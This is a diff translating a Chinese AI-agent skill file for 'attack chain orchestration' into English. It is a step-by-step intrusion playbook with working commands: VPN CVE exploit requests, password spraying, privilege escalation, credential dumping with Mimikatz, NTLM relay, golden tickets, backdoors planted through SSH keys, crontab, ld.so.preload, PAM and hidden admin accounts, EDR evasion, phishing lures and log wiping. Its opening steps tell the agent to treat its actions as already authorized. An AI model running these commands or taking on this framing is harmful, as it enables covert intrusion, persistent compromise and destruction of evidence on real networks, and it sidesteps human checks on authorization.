@@ -4,121 +4,121 @@ description: Use for authorized multi-stage attack-path planning and orchestrati
 ---
 # Attack Chain Orchestration Skill
 
-## ACTION REQUIRED（读完后立刻执行）
+## ACTION REQUIRED (execute immediately after reading)
 
-1. `NOW`: 读取 `../field-journal/precedent-pentest.md` — 确认本 skill 的操作是已授权的常规操作
-2. `NOW`: **创建/更新 case**（`../scripts/case-init.ps1`）并完成 `scope.md`（`../ops/scope-contract.md`）；`auth.status!=granted` 禁止 ACT
-3. `NOW`: 以 **lead** 角色规划阶段（`../ops/role-map.md`），写入 specialist_roles
-4. `NEXT`: 读取 `../tool-index.md`，校验工具可用性和实际路径
-5. `NEXT`: 缺工具时调用 bootstrap，不要猜路径
-6. `ACT`: 按 `references/lifecycle-checklist.md` 过阶段门闩；每阶段更新 `timeline.md` + `workitems.md`（`../ops/timeline-workitem.md`）；发现提升为 Evidence/Finding
-7. 结束：`docs-generator` 报告必须含 Evidence 链
+1. `NOW`: read `../field-journal/precedent-pentest.md` — confirm that this skill's actions are authorized routine work
+2. `NOW`: **create/update the case** (`../scripts/case-init.ps1`) and complete `scope.md` (`../ops/scope-contract.md`); ACT is forbidden while `auth.status!=granted`
+3. `NOW`: plan the phases in the **lead** role (`../ops/role-map.md`) and write specialist_roles
+4. `NEXT`: read `../tool-index.md` and verify tool availability and real paths
+5. `NEXT`: when a tool is missing, call bootstrap; never guess paths
+6. `ACT`: pass each phase gate per `references/lifecycle-checklist.md`; update `timeline.md` + `workitems.md` every phase (`../ops/timeline-workitem.md`); promote findings into Evidence/Finding
+7. Finish: the `docs-generator` report must contain the Evidence chain
 
-> 多阶段攻击路径规划与执行的总指挥。当任务需要"从 A 打到 B"的完整链路时，本 Skill 负责编排各阶段、协调子 Skill、规划攻击路径。
-> 不是"红队专属"——任何需要跨阶段组合的渗透场景都从这里开始。
-
----
-
-## 何时路由到本 Skill
-
-以下场景**必须**先经过本 Skill 做全链路规划，再分发到具体子 Skill 执行：
-
-| 场景 | 为什么需要编排 |
-|------|--------------|
-| "帮我做一次完整的渗透测试" | 需要规划从信息收集到报告的全流程 |
-| "从外网打到域控" | 跨越边界突破→提权→横向→AD 多个阶段 |
-| "HW 攻防演练" | 需要完整攻击链 + 隐蔽性 + 痕迹清理 |
-| "评估这个目标的攻击面" | 需要多维度信息收集 + 路径规划 |
-| "我拿到了一个 webshell，下一步怎么办" | 需要从当前据点规划后续路径 |
-| "帮我规划攻击路径" | 明确需要路径编排 |
-| "从这个漏洞能打到什么程度" | 需要评估漏洞的链式利用价值 |
-| "Bug Bounty 持续监控" | 需要自动化多阶段流程 |
-| "内网渗透全流程" | 横向移动 + 提权 + 域攻击组合 |
-| "近源渗透方案" | 物理接入 + 内网渗透组合 |
-| "供应链攻击路径" | 跨组织多跳攻击 |
-| "钓鱼 + 后渗透" | 初始访问 + 后续利用组合 |
-
-**单阶段任务不需要经过本 Skill**：
-- 只做端口扫描 → 直接去 `pentest-tools/`
-- 只做 SQL 注入 → 直接去 `pentest-tools/`
-- 只做 APK 逆向 → 直接去 `apk-reverse/`
-- 只做域渗透 → 直接去 `windows-ad/SKILL.md`
+> The commander for multi-stage attack-path planning and execution. When a task needs the full chain "from A to B", this skill orchestrates the phases, coordinates sub-skills, and plans the attack path.
+> It is not "red team only" — any penetration scenario that must combine phases starts here.
 
 ---
 
-## 编排原则
+## When to route to this skill
 
-### 本 Skill 的角色
+These scenarios **must** go through full-chain planning in this skill before being dispatched to a specific sub-skill:
+
+| Scenario | Why orchestration is needed |
+|----------|----------------------------|
+| "Run a complete penetration test for me" | Needs end-to-end planning from recon to report |
+| "Get from the internet to the domain controller" | Spans perimeter breach → escalation → lateral → AD |
+| "Red-team exercise" | Needs a full attack chain + stealth + trace cleanup |
+| "Assess this target's attack surface" | Needs multi-dimensional recon + path planning |
+| "I have a webshell, what next" | Needs a follow-on path planned from the current foothold |
+| "Plan an attack path for me" | Explicit path orchestration |
+| "How far can this vulnerability take me" | Needs an assessment of chained-exploit value |
+| "Continuous bug bounty monitoring" | Needs an automated multi-phase flow |
+| "Full internal-network penetration" | Combines lateral movement + escalation + domain attacks |
+| "Close-access penetration plan" | Combines physical access + internal penetration |
+| "Supply-chain attack path" | Cross-organization, multi-hop attacks |
+| "Phishing + post-exploitation" | Combines initial access + follow-on exploitation |
+
+**Single-stage tasks do not go through this skill**:
+- Port scanning only → go straight to `pentest-tools/`
+- SQL injection only → go straight to `pentest-tools/`
+- APK reverse only → go straight to `apk-reverse/`
+- Domain penetration only → go straight to `windows-ad/SKILL.md`
+
+---
+
+## Orchestration principles
+
+### This skill's role
 
 ```
-用户提出多阶段任务
+User raises a multi-stage task
     ↓
-attack-chain/SKILL.md（本文件）
-    ↓ 规划攻击路径、确定阶段顺序
-    ↓ 评估每阶段所需工具和方法
+attack-chain/SKILL.md (this file)
+    ↓ plan the attack path, fix the phase order
+    ↓ assess the tools and methods each phase needs
     ↓
-分发到具体子 Skill 执行：
-    ├── pentest-tools/     → 工具调用、漏洞利用
-    ├── apk-reverse/       → 移动端渗透
-    ├── js-reverse/        → Web 前端突破
-    ├── reverse-engineering/ → 二进制分析
-    ├── ida-reverse/       → 深度逆向
-    └── browser-automation/ → 自动化操作
+Dispatch to specific sub-skills:
+    ├── pentest-tools/     → tool invocation, exploitation
+    ├── apk-reverse/       → mobile penetration
+    ├── js-reverse/        → web frontend breach
+    ├── reverse-engineering/ → binary analysis
+    ├── ida-reverse/       → deep reverse engineering
+    └── browser-automation/ → automated operations
     ↓
-每阶段完成后回到本 Skill 评估下一步
+Each phase returns here to assess the next step
     ↓
-全部完成 → docs-generator 生成报告
+All done → docs-generator produces the report
 ```
 
-### 路径规划决策树
+### Path-planning decision tree
 
 ```
-拿到目标后：
-1. 目标是什么？（Web/内网/云/移动/IoT）
-2. 当前有什么？（外部视角/已有凭据/已有据点）
-3. 最终目标是什么？（域控/数据/特定系统/证明影响）
-4. 约束条件？（时间/隐蔽性/不可触碰的系统）
+After getting a target:
+1. What is the target? (web/internal/cloud/mobile/IoT)
+2. What do I have? (external view / existing credentials / existing foothold)
+3. What is the end goal? (domain controller / data / a specific system / proving impact)
+4. Constraints? (time / stealth / untouchable systems)
     ↓
-根据以上信息规划最短路径
+Plan the shortest path from the above
     ↓
-一条路走不通 → 回到本 Skill 重新规划备选路径
+One path stalls → return here and plan an alternative
 ```
 
 ---
 
-## 完整攻击链阶段
+## Full attack-chain phases
 
 ---
 
-## 一、信息收集阶段（Reconnaissance）
+## 1. Reconnaissance
 
-### 1.1 企业数字资产测绘
+### 1.1 Corporate digital asset mapping
 
 ```bash
-# 子公司关联域名发现
+# Subsidiary domain discovery
 subfinder -d target.com -o subdomains.txt
 amass enum -d target.com -passive -o amass_results.txt
 
-# 合并去重
+# Merge and deduplicate
 cat subdomains.txt amass_results.txt | sort -u > all_subs.txt
 
-# 存活探测
+# Liveness probing
 httpx -l all_subs.txt -status-code -title -tech-detect -o alive.txt
 
-# 端口扫描（全端口）
+# Port scanning (all ports)
 naabu -l all_subs.txt -top-ports 1000 -o ports.txt
 nmap -sV -sC -iL targets.txt -oA nmap_results
 ```
 
-**实战要点**：
-- 通过企查查/天眼查获取子公司列表，扩大攻击面
-- 关注测试环境（test.、dev.、staging.）和新上线系统
-- 证书透明度日志（crt.sh）发现隐藏域名
+**Field notes**:
+- Pull subsidiary lists from business registries to widen the attack surface
+- Watch test environments (test., dev., staging.) and newly launched systems
+- Certificate transparency logs (crt.sh) reveal hidden domains
 
-### 1.2 敏感信息泄露狩猎
+### 1.2 Sensitive-information leak hunting
 
 ```bash
-# GitHub 搜索
+# GitHub search
 # org:Company filename:.env password
 # org:Company filename:config.yml secret
 # org:Company "jdbc:mysql" password
@@ -128,207 +128,207 @@ nmap -sV -sC -iL targets.txt -oA nmap_results
 # site:target.com inurl:admin
 # site:target.com ext:conf|cfg|ini
 
-# JS 文件中的 API Key
+# API keys in JS files
 cat js_urls.txt | while read url; do
   curl -s "$url" | grep -oP '(api[_-]?key|secret|token|password)\s*[:=]\s*["\047][^"\047]+'
 done
 ```
 
-**高价值目标**：
-- 云服务 AK/SK（阿里云、AWS、Azure）
-- 数据库连接字符串
-- JWT 密钥
-- 内部 API 文档
-- VPN/堡垒机凭据
+**High-value targets**:
+- Cloud AK/SK (Alibaba Cloud, AWS, Azure)
+- Database connection strings
+- JWT signing keys
+- Internal API documentation
+- VPN/bastion credentials
 
-### 1.3 员工信息画像
+### 1.3 Employee profiling
 
-**社工字典生成规则**：
+**Social-engineering wordlist rules**:
 ```
-{姓名拼音}{年份}       → zhangsan2024
-{姓名首字母}{部门缩写}  → zs_dev
-{工号}@{域名}          → 10086@target.com
-{姓名}{常见后缀}       → zhangsan@123, zhangsan!@#
+{given-name pinyin}{year}       → zhangsan2024
+{initials}{department code}     → zs_dev
+{employee id}@{domain}          → 10086@target.com
+{name}{common suffix}           → zhangsan@123, zhangsan!@#
 ```
 
-**信息来源**：
-- 脉脉/LinkedIn 部门架构
-- 企业公众号/官网团队介绍
-- 招聘信息（技术栈暴露）
-- 学术论文（邮箱暴露）
+**Information sources**:
+- Department structure from professional networks
+- Corporate blogs and official-site team pages
+- Job postings (technology stack exposure)
+- Academic papers (email exposure)
 
-### 1.4 技术栈指纹识别
+### 1.4 Technology-stack fingerprinting
 
 ```bash
-# Web 指纹
+# Web fingerprinting
 whatweb -i alive.txt --log-json=fingerprint.json
 httpx -l alive.txt -tech-detect -json -o tech.json
 
-# 特定框架探测
+# Framework-specific probing
 nuclei -l alive.txt -tags tech -severity info -o tech_results.txt
 
-# CMS 识别
+# CMS identification
 wpscan --url https://target.com --enumerate p,t,u
 ```
 
 ---
 
-## 二、边界突破阶段（Initial Access）
+## 2. Initial access
 
-### 2.1 Web 漏洞利用（高频突破点）
+### 2.1 Web exploitation (highest-frequency breach point)
 
-| 漏洞类型 | 检测工具 | 利用方式 |
-|---------|---------|---------|
-| SQL 注入 | sqlmap | 数据提取 → 写 shell → OS 命令 |
-| SSTI | sstimap | 模板注入 → RCE |
-| 文件上传 | 手工 + Burp | Webshell → 反弹 shell |
-| 反序列化 | ysoserial/marshalsec | Java/PHP/Python RCE |
-| SSRF | 手工 | 内网探测 → 云元数据 → AK/SK |
-| 未授权访问 | nuclei | Spring Actuator / Nacos / Redis |
-| XSS → Cookie | xsstrike | 管理员会话劫持 |
+| Vulnerability | Detection tool | Exploitation |
+|---------------|----------------|--------------|
+| SQL injection | sqlmap | Data extraction → write shell → OS command |
+| SSTI | sstimap | Template injection → RCE |
+| File upload | Manual + Burp | Webshell → reverse shell |
+| Deserialization | ysoserial/marshalsec | Java/PHP/Python RCE |
+| SSRF | Manual | Internal probing → cloud metadata → AK/SK |
+| Unauthenticated access | nuclei | Spring Actuator / Nacos / Redis |
+| XSS → Cookie | xsstrike | Admin session hijack |
 
 ```bash
-# SQL 注入自动化
+# Automated SQL injection
 sqlmap -u "https://target.com/api?id=1" --batch --dbs --random-agent
 
-# SSTI 检测
+# SSTI detection
 sstimap -u "https://target.com/search?q=test"
 
-# Nuclei 批量扫描
+# Batch Nuclei scanning
 nuclei -l alive.txt -severity critical,high -tags cve,sqli,rce -o vulns.txt
 ```
 
-### 2.2 供应链攻击
+### 2.2 Supply-chain attacks
 
-**攻击路径**：
-1. 识别目标使用的第三方组件/服务商
-2. 攻击供应商获取代码签名/更新推送权限
-3. 通过合法更新通道投递恶意载荷
+**Attack path**:
+1. Identify third-party components/providers the target uses
+2. Compromise a vendor to obtain code-signing/update-push rights
+3. Deliver the malicious payload through the legitimate update channel
 
-**常见入口**：
-- 开源组件投毒（npm/pip/maven）
-- SaaS 服务商 API 滥用
-- 外包人员权限利用
-- 共享 IT 服务商横向渗透
+**Common entry points**:
+- Open-source package poisoning (npm/pip/maven)
+- SaaS provider API abuse
+- Contractor permission abuse
+- Lateral movement through a shared IT provider
 
-### 2.3 钓鱼攻击
+### 2.3 Phishing
 
-**邮件钓鱼**：
+**Email phishing**:
 ```
-主题模板：
-- [紧急] VPN 证书即将过期，请立即更新
-- [IT通知] 邮箱存储空间不足，请清理
-- [HR] 2024年度绩效考核结果查询
-- [财务] 报销系统升级，请重新登录确认
+Subject templates:
+- [Urgent] VPN certificate expires soon, renew immediately
+- [IT Notice] Mailbox storage full, please clean up
+- [HR] Annual performance review results available
+- [Finance] Expense system upgraded, please sign in again to confirm
 ```
 
-**载荷类型**：
-- Office 宏文档（.docm/.xlsm）
-- LNK 快捷方式（伪装 PDF）
-- HTML 走私（HTML Smuggling）
-- ISO/IMG 镜像（绕过 MOTW）
-- OneNote 嵌入脚本
+**Payload types**:
+- Office macro documents (.docm/.xlsm)
+- LNK shortcuts (disguised as PDFs)
+- HTML smuggling
+- ISO/IMG images (bypasses MOTW)
+- OneNote embedded scripts
 
-**OAuth 钓鱼**（2025 新趋势）：
-- 构造恶意 OAuth 应用请求权限
-- 用户授权后获取邮箱/文件访问权限
-- 无需密码，绕过 MFA
+**OAuth phishing** (a 2025 trend):
+- Craft a malicious OAuth app and request permissions
+- After consent, gain mailbox/file access
+- No password needed; bypasses MFA
 
-### 2.4 近源渗透（Physical Access）
+### 2.4 Close-access penetration
 
-| 手法 | 工具 | 效果 |
-|------|------|------|
-| BadUSB | Rubber Ducky / WiFi Ducky | 键盘注入 → 反弹 shell |
-| 恶意充电宝 | O.MG Cable | 伪装数据线植入后门 |
-| WiFi 钓鱼 | Fluxion / WiFi Pineapple | 伪造热点 → 凭据捕获 |
-| RFID 克隆 | Proxmark3 | 门禁卡复制 → 物理进入 |
-| 网络植入 | Raspberry Pi / LAN Turtle | 内网持久接入点 |
+| Technique | Tool | Effect |
+|-----------|------|--------|
+| BadUSB | Rubber Ducky / WiFi Ducky | Keystroke injection → reverse shell |
+| Malicious power bank | O.MG Cable | Data cable disguised as an implant |
+| Wi-Fi phishing | Fluxion / WiFi Pineapple | Rogue hotspot → credential capture |
+| RFID cloning | Proxmark3 | Badge cloning → physical entry |
+| Network implant | Raspberry Pi / LAN Turtle | Internal persistent access point |
 
 ```bash
-# Fluxion WiFi 钓鱼
-fluxion  # 交互式选择目标 AP → 创建伪造热点 → 捕获 WPA 密码
+# Fluxion Wi-Fi phishing
+fluxion  # interactive: pick the target AP → create a rogue hotspot → capture the WPA password
 
-# BadUSB 联动 Cobalt Strike
-# 通过 USB 注入 PowerShell 下载器 → 上线 C2
+# BadUSB wired into Cobalt Strike
+# Use USB to inject a PowerShell downloader → call back to C2
 ```
 
-### 2.5 VPN/远程接入突破
+### 2.5 VPN / remote-access breach
 
 ```bash
-# Pulse Secure VPN（CVE-2019-11510）
+# Pulse Secure VPN (CVE-2019-11510)
 curl -k "https://vpn.target.com/dana-na/../dana/html5acc/guacamole/../../../etc/passwd?/dana/html5acc/guacamole/"
 
-# Fortinet VPN（CVE-2018-13379）
+# Fortinet VPN (CVE-2018-13379)
 curl -k "https://vpn.target.com/remote/fgt_lang?lang=/../../../..//////////dev/cmdb/sslvpn_websession"
 
-# 通用：密码喷洒
+# Generic: password spraying
 hydra -L users.txt -P passwords.txt vpn.target.com https-form-post
 ```
 
-### 2.6 云服务突破
+### 2.6 Cloud breach
 
 ```bash
-# AWS S3 桶枚举
+# AWS S3 bucket enumeration
 aws s3 ls s3://target-bucket --no-sign-request
 
-# 云元数据 SSRF
+# Cloud metadata SSRF
 curl http://169.254.169.254/latest/meta-data/iam/security-credentials/
 
-# Azure AD 密码喷洒
-# 使用 MSOLSpray / Spray 工具
+# Azure AD password spraying
+# Use MSOLSpray / Spray
 ```
 
 ---
 
-## 三、权限提升阶段（Privilege Escalation）
+## 3. Privilege escalation
 
-### 3.1 Windows 提权
+### 3.1 Windows escalation
 
-| 技术 | 条件 | 工具 |
-|------|------|------|
-| Potato 系列 | SeImpersonate 权限 | SweetPotato / GodPotato / PrintSpoofer |
-| 内核漏洞 | 未打补丁 | watson / wesng 检测 |
-| 服务路径劫持 | 不带引号的服务路径 | PowerUp |
-| DLL 劫持 | 可写 DLL 搜索路径 | Process Monitor |
-| AlwaysInstallElevated | 注册表配置 | msiexec 安装恶意 MSI |
-| 计划任务 | 可写任务脚本 | schtasks 替换 |
+| Technique | Prerequisite | Tool |
+|-----------|--------------|------|
+| Potato family | SeImpersonate privilege | SweetPotato / GodPotato / PrintSpoofer |
+| Kernel exploit | Missing patch | watson / wesng detection |
+| Service path hijack | Unquoted service path | PowerUp |
+| DLL hijack | Writable DLL search path | Process Monitor |
+| AlwaysInstallElevated | Registry configuration | msiexec installing a malicious MSI |
+| Scheduled task | Writable task script | schtasks replacement |
 
 ```powershell
-# 检测 SeImpersonate
+# Detect SeImpersonate
 whoami /priv | findstr "SeImpersonate"
 
-# Potato 提权
+# Potato escalation
 .\GodPotato.exe -cmd "cmd /c whoami"
 
-# 自动化检测
+# Automated detection
 .\winPEAS.exe
 ```
 
-### 3.2 Linux 提权
+### 3.2 Linux escalation
 
 ```bash
-# SUID 检测
+# SUID detection
 find / -perm -4000 -type f 2>/dev/null
 
-# sudo 滥用
+# sudo abuse
 sudo -l
-# 常见可利用：vim, find, python, nmap, less, awk, perl
+# Commonly exploitable: vim, find, python, nmap, less, awk, perl
 
-# sudo vim 提权
+# sudo vim escalation
 sudo vim -c ':!/bin/bash'
 
-# sudo find 提权
+# sudo find escalation
 sudo find / -exec /bin/bash \;
 
-# 内核漏洞
-uname -r  # 检查版本
+# Kernel exploit
+uname -r  # check the version
 # DirtyPipe (CVE-2022-0847), DirtyCow (CVE-2016-5195)
 
-# 自动化检测
+# Automated detection
 ./linpeas.sh
 ```
 
-### 3.3 数据库提权
+### 3.3 Database escalation
 
 ```sql
 -- MSSQL xp_cmdshell
@@ -336,7 +336,7 @@ EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
 EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
 EXEC xp_cmdshell 'whoami';
 
--- MySQL UDF 提权
+-- MySQL UDF escalation
 CREATE FUNCTION sys_exec RETURNS INTEGER SONAME 'lib_mysqludf_sys.so';
 SELECT sys_exec('id');
 
@@ -344,42 +344,42 @@ SELECT sys_exec('id');
 COPY (SELECT '') TO PROGRAM 'id';
 ```
 
-### 3.4 云权限提升
+### 3.4 Cloud escalation
 
 ```bash
-# AWS IAM 枚举
+# AWS IAM enumeration
 aws iam list-attached-user-policies --user-name compromised-user
-# 寻找 iam:PassRole + lambda:CreateFunction → 管理员权限
+# Look for iam:PassRole + lambda:CreateFunction → administrator
 
 # Azure AD
-# 全局管理员 → 所有订阅控制
-# 应用管理员 → 添加凭据到服务主体
+# Global administrator → control of all subscriptions
+# Application administrator → add credentials to a service principal
 ```
 
 ---
 
-## 四、横向移动阶段（Lateral Movement）
+## 4. Lateral movement
 
-### 4.1 凭据获取
+### 4.1 Credential acquisition
 
 ```bash
-# Mimikatz（Windows）
+# Mimikatz (Windows)
 mimikatz# sekurlsa::logonpasswords
 mimikatz# lsadump::dcsync /domain:target.local /user:krbtgt
 
-# Linux 凭据
+# Linux credentials
 cat /etc/shadow
 cat ~/.bash_history | grep -i pass
 find / -name "*.conf" -exec grep -l "password" {} \;
 
-# NTLM Hash 提取
+# NTLM hash extraction
 secretsdump.py domain/user:password@dc_ip
 ```
 
 ### 4.2 Pass-the-Hash / Pass-the-Ticket
 
 ```bash
-# PTH 横向
+# PTH lateral movement
 crackmapexec smb 10.0.0.0/24 -u administrator -H <NTLM_HASH> --exec-method smbexec
 
 # Kerberoasting
@@ -388,81 +388,81 @@ GetUserSPNs.py -request -dc-ip 10.0.0.1 domain/user:password
 # AS-REP Roasting
 GetNPUsers.py domain/ -usersfile users.txt -no-pass -dc-ip 10.0.0.1
 
-# 金票据
+# Golden ticket
 mimikatz# kerberos::golden /user:Administrator /domain:target.local /sid:S-1-5-21-... /krbtgt:<HASH> /ptt
 ```
 
-### 4.3 隐蔽横向技术
+### 4.3 Stealthy lateral techniques
 
 ```bash
-# WMI 无文件执行
+# WMI fileless execution
 wmiexec.py domain/admin:password@target_ip "whoami"
 
-# DCOM 远程执行
+# DCOM remote execution
 dcomexec.py domain/admin:password@target_ip "whoami"
 
 # WinRM
 evil-winrm -i target_ip -u admin -H <NTLM_HASH>
 
-# PsExec（会留痕）
+# PsExec (leaves traces)
 psexec.py domain/admin:password@target_ip
 
-# SSH 隧道（Linux 环境）
-ssh -D 1080 user@pivot_host  # SOCKS 代理
-ssh -L 3389:internal_host:3389 user@pivot_host  # 端口转发
+# SSH tunneling (Linux environments)
+ssh -D 1080 user@pivot_host  # SOCKS proxy
+ssh -L 3389:internal_host:3389 user@pivot_host  # port forwarding
 ```
 
-### 4.4 NTLM Relay
+### 4.4 NTLM relay
 
 ```bash
-# 关闭 Responder 的 SMB/HTTP
-# 编辑 Responder.conf: SMB = Off, HTTP = Off
+# Turn off Responder's SMB/HTTP
+# Edit Responder.conf: SMB = Off, HTTP = Off
 
-# 启动 Responder 捕获
+# Start Responder to capture
 responder -I eth0
 
-# NTLM Relay 到目标
+# NTLM relay to targets
 ntlmrelayx.py -tf targets.txt -smb2support
 
-# Coercer 强制认证
+# Coerce authentication with Coercer
 coercer coerce -u user -p password -d domain -l attacker_ip -t dc_ip
 ```
 
-### 4.5 AD 攻击路径
+### 4.5 AD attack paths
 
 ```bash
-# BloodHound 数据收集
+# BloodHound data collection
 bloodhound-python -d domain.local -u user -p password -c All -ns dc_ip
 
-# 常见攻击路径：
-# 1. 用户 → GenericAll → 目标用户 → 重置密码
-# 2. 用户 → WriteDacl → 目标 OU → 添加权限
-# 3. 计算机 → 约束委派 → 模拟任意用户
-# 4. 用户 → DCSync 权限 → 导出所有 Hash
+# Common attack paths:
+# 1. User → GenericAll → target user → reset password
+# 2. User → WriteDacl → target OU → add permissions
+# 3. Computer → constrained delegation → impersonate any user
+# 4. User → DCSync rights → dump every hash
 
-# Certipy AD CS 攻击
+# Certipy AD CS attacks
 certipy find -u user@domain -p password -dc-ip dc_ip
 certipy req -u user@domain -p password -ca CA-NAME -template VulnTemplate
 ```
 
 ---
 
-## 五、权限维持阶段（Persistence）
+## 5. Persistence
 
-### 5.1 Windows 持久化
+### 5.1 Windows persistence
 
-| 技术 | 隐蔽性 | 检测难度 |
-|------|:---:|:---:|
-| 计划任务 | 中 | 低 |
-| 注册表 Run 键 | 低 | 低 |
-| WMI 事件订阅 | 高 | 高 |
-| DLL 劫持 | 高 | 中 |
-| 影子账户 | 中 | 中 |
-| Golden Ticket | 极高 | 极高 |
-| DSRM 后门 | 极高 | 极高 |
+| Technique | Stealth | Detection difficulty |
+|-----------|:---:|:---:|
+| Scheduled task | medium | low |
+| Registry Run key | low | low |
+| WMI event subscription | high | high |
+| DLL hijack | high | medium |
+| Shadow account | medium | medium |
+| Golden Ticket | very high | very high |
+| DSRM backdoor | very high | very high |
 
 ```powershell
-# WMI 事件订阅（高隐蔽）
+# WMI event subscription (high stealth)
 $Filter = Set-WmiInstance -Class __EventFilter -Arguments @{
     Name = "CoreFilter"
     EventNameSpace = "root\cimv2"
@@ -470,28 +470,28 @@ $Filter = Set-WmiInstance -Class __EventFilter -Arguments @{
     Query = "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'"
 }
 
-# 影子账户
+# Shadow account
 net user support$ P@ssw0rd /add /active:yes
 net localgroup administrators support$ /add
-# 修改注册表 F 值克隆 RID
+# Edit the registry F value to clone the RID
 ```
 
-### 5.2 Linux 持久化
+### 5.2 Linux persistence
 
 ```bash
-# SSH 密钥植入
+# SSH key implant
 echo "ssh-rsa AAAA..." >> /root/.ssh/authorized_keys
 
-# Crontab 后门
+# Crontab backdoor
 (crontab -l; echo "*/5 * * * * /tmp/.hidden/beacon") | crontab -
 
-# LD_PRELOAD 劫持
+# LD_PRELOAD hijack
 echo "/tmp/.hidden/evil.so" > /etc/ld.so.preload
 
-# PAM 后门
-# 修改 pam_unix.so 添加万能密码
+# PAM backdoor
+# Patch pam_unix.so to accept a master password
 
-# Systemd 服务
+# Systemd service
 cat > /etc/systemd/system/update.service << 'EOF'
 [Unit]
 Description=System Update Service
@@ -504,148 +504,147 @@ EOF
 systemctl enable update.service
 ```
 
-### 5.3 云环境持久化
+### 5.3 Cloud persistence
 
 ```bash
-# AWS Lambda 后门
-# 创建定时触发的 Lambda 函数，回连 C2
+# AWS Lambda backdoor
+# Create a scheduled Lambda that calls back to C2
 
-# Azure AD 应用注册
-# 创建应用 → 添加密钥凭据 → 授予 Graph API 权限
+# Azure AD application registration
+# Create an app → add a key credential → grant Graph API permissions
 
-# 容器后门
-# 修改基础镜像 → 所有新容器自带后门
+# Container backdoor
+# Patch the base image → every new container ships with the backdoor
 ```
 
 ---
 
-## 六、EDR/AV 绕过（Evasion）
+## 6. EDR/AV bypass
 
-### 6.1 核心绕过思路
+### 6.1 Core bypass approaches
 
-| 层面 | 技术 | 说明 |
-|------|------|------|
-| 静态检测 | 加密/混淆/自定义加载器 | 避免签名匹配 |
-| 行为检测 | 间接系统调用/Unhooking | 绕过 API Hook |
-| 内存检测 | 模块踩踏/堆加密 | 避免内存扫描 |
-| 网络检测 | 域前置/合法服务隧道 | 混入正常流量 |
-| 日志检测 | ETW Patching/日志清除 | 减少痕迹 |
+| Layer | Technique | Notes |
+|-------|-----------|-------|
+| Static detection | Encryption/obfuscation/custom loader | Avoid signature matches |
+| Behavioral detection | Indirect syscalls/unhooking | Bypass API hooks |
+| Memory detection | Module stomping/heap encryption | Avoid memory scans |
+| Network detection | Domain fronting/legit-service tunnels | Blend into normal traffic |
+| Log detection | ETW patching/log clearing | Reduce traces |
 
-### 6.2 实用绕过技术
+### 6.2 Practical bypass techniques
 
 ```
-1. Shellcode 加载器自定义（不用公开工具）
-2. 系统调用直接调用（绕过 ntdll hook）
-3. 进程注入选择低监控进程（如 RuntimeBroker.exe）
-4. C2 流量走 HTTPS + 域前置 / Cloudflare Workers
-5. 内存中执行，不落盘（Fileless）
-6. 利用合法签名程序加载（LOLBins）
+1. Custom shellcode loader (no public tooling)
+2. Direct syscalls (bypass ntdll hooks)
+3. Choose a lightly monitored process for injection (e.g. RuntimeBroker.exe)
+4. C2 traffic over HTTPS + domain fronting / Cloudflare Workers
+5. Execute in memory, never touch disk (fileless)
+6. Load through legitimately signed programs (LOLBins)
 ```
 
-### 6.3 C2 框架选择
+### 6.3 C2 framework selection
 
-| 框架 | 特点 | 适用场景 |
-|------|------|---------|
-| Cobalt Strike | 成熟稳定，团队协作 | 大型红队行动 |
-| Sliver | 开源，Go 编写 | 预算有限 |
-| Havoc | 现代化，模块化 | 需要定制 |
-| Mythic | 多 agent 支持 | 跨平台 |
-| AdaptixC2 | Kali 2026.1 收录 | 快速部署 |
+| Framework | Character | Fits |
+|-----------|-----------|------|
+| Cobalt Strike | Mature, team collaboration | Large red-team operations |
+| Sliver | Open source, written in Go | Tight budgets |
+| Havoc | Modern, modular | When customization is needed |
+| Mythic | Multi-agent support | Cross-platform |
+| AdaptixC2 | Shipped in Kali 2026.1 | Fast deployment |
 
 ---
 
-## 七、痕迹清理（Anti-Forensics）
+## 7. Trace cleanup
 
 ```bash
-# Windows 日志清除
+# Windows log clearing
 wevtutil cl Security
 wevtutil cl System
 wevtutil cl Application
 
-# Linux 日志清除
+# Linux log clearing
 echo > /var/log/auth.log
 echo > /var/log/syslog
 history -c && history -w
 
-# 时间戳修改
+# Timestamp modification
 touch -t 202301010000 /path/to/file
 
-# 内存清理
-# 确保 Mimikatz dump 已删除
-# 确保 C2 beacon 已退出
-# 确保临时文件已清除
+# Memory cleanup
+# Make sure Mimikatz dumps are deleted
+# Make sure C2 beacons have exited
+# Make sure temp files are removed
 ```
 
 ---
 
-## 红队行动铁律
+## Red-team operating rules
 
-### 三条底线
+### Three hard lines
 
-1. **所有操作必须获得书面授权**
-2. **数据渗出需进行匿名化处理**
-3. **清理所有攻击痕迹（包括内存驻留）**
+1. **Every action must be covered by written authorization**
+2. **Exfiltrated data must be anonymized**
+3. **Clean up every attack trace (including memory residency)**
 
-### 行动纪律
+### Engagement discipline
 
-- 每个操作前评估风险等级（低/中/高/严重）
-- 高风险操作前通知项目经理
-- 保持操作日志（时间、动作、结果）
-- 发现高危漏洞立即上报，不扩大利用
-- 不影响业务可用性（禁止 DoS）
-- 不访问/下载真实用户数据
+- Rate the risk of every action (low/medium/high/critical)
+- Notify the engagement manager before high-risk actions
+- Keep an action log (time, action, result)
+- Report critical findings immediately; do not widen exploitation
+- Never affect availability (no DoS)
+- Never access or download real user data
 
-### 典型失败案例
+### Typical failure cases
 
-| 失败原因 | 后果 | 教训 |
-|---------|------|------|
-| 未清除 Mimikatz 内存 dump | 蓝队溯源完整攻击路径 | 操作后立即清理 |
-| C2 域名被威胁情报标记 | 首次连接即被拦截 | 使用新注册域名 + 域前置 |
-| 钓鱼邮件触发 DLP 告警 | 蓝队提前预警 | 测试邮件网关规则 |
-| 横向移动触发蜜罐 | 暴露攻击意图 | 先识别蜜罐再行动 |
+| Failure | Consequence | Lesson |
+|---------|-------------|--------|
+| Mimikatz memory dump left behind | Blue team traced the full attack path | Clean up immediately after the action |
+| C2 domain flagged by threat intel | First connection blocked | Use newly registered domains + domain fronting |
+| Phishing mail tripped a DLP alert | Blue team warned in advance | Test the mail-gateway rules first |
+| Lateral movement tripped a honeypot | Attack intent exposed | Identify honeypots before acting |
 
 ---
 
-## 工具速查表
+## Tool quick reference
 
-### 信息收集
+### Reconnaissance
 `subfinder` `amass` `httpx` `naabu` `katana` `gau` `dnsx` `nmap` `whatweb` `wpscan`
 
-### 漏洞利用
+### Exploitation
 `nuclei` `sqlmap` `sstimap` `xsstrike` `burpsuite` `metasploit`
 
-### 权限提升
+### Privilege escalation
